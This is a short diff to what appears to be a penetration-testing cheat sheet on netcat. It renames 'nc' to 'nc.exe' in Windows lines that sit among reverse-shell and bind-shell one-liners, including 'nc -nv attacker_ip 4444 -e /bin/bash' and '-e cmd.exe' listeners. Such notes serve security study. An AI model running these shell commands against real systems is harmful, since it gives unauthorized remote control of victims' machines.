@@ -22,12 +22,12 @@ root@kali:~# nc -h
 * Victim can ping attacker
 * Attacker to listen: nc -nlvp 4444
 * Linux victim to execute reverse shell: nc -nv attacker_ip 4444 -e /bin/bash
-* Windows victim to execute reverse shell: nc -nv attacker_ip 4444 -e cmd.exe
+* Windows victim to execute reverse shell: nc.exe -nv attacker_ip 4444 -e cmd.exe
 
 ### Create direct shell using nc.exe
 * **-e /bin/bash for Linux victim and -e cmd.exe for Windows victim**
 * Attacker can ping victim
-* Windows victim to listen: nc -nlvp 4444 -e cmd.exe
+* Windows victim to listen: nc.exe -nlvp 4444 -e cmd.exe
 * Linux victim to listen: nc -nlvp 4444 -e /bin/bash
 * Attacker to connect to victim: nc -nv victim_ip 4444
 
